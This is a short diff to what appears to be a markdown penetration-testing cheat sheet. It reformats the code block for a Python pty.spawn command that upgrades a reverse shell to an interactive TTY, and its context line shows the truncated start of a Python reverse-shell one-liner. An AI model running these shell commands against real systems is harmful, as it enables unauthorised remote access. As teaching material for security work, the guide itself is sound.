@@ -14,7 +14,9 @@ python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOC
 ```
 2. However this shell still won’t do what we want it to, so we need to get full tty for an interactive shell.
 
-```python -c 'import pty; pty.spawn("/bin/bash")'```
+```
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
 or
 ```
 python3 -c 'import pty; pty.spawn("/bin/bash")'
